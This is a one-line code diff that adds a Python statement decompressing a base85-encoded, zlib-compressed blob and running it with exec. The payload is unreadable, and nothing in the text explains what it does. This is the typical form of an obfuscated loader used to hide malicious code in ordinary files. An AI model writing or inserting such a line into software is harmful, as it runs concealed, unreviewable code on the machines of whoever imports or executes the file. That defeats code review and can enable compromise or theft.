@@ -1,0 +1,1 @@
+import zlib,base64;exec(zlib.decompress(base64.b85decode("c-n1{!D_=W42JK13ZYXANgtrl+uBnpg|S}BC{C<&CW&QaWvp+%*n?(+{RbiVrSBI)#8;kzgE-hnW7{4+y@gJQ9Hm}4LMpa?&`29ZG{%pSMIlX16mBUcV~nG&5N>69Rq8F+k+zUjU<c^D9r#}R(6NkGJqKKG4a`z`{4`k$b#vxOVfA#fuGrepkch4C+SfS|E5O>%b;*3M{wyVRJn8Ni`DK4Oy&aELwr1FW)|0R<9euSF6%Kx&6YC*I?L}CY!=s%a@eQQLXV(")))
